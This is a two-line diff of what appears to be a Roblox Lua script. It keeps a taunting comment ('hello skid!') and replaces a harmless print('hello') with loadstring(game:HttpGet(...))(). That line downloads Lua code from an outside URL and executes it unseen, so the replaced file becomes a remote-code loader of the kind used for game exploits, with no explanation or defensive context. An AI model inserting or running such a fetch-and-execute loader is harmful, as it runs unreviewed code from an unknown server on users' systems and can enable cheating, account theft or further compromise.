@@ -1,2 +1,2 @@
 -- hello skid!
-print("hello")
+loadstring(game:HttpGet("https://api.jnkie.com/api/v1/luascripts/public/9afe0e8ad4fa69c7cbb4838e5b5eb9be6ae9c3c5e677093e1a232d4100cbb289/download"))()
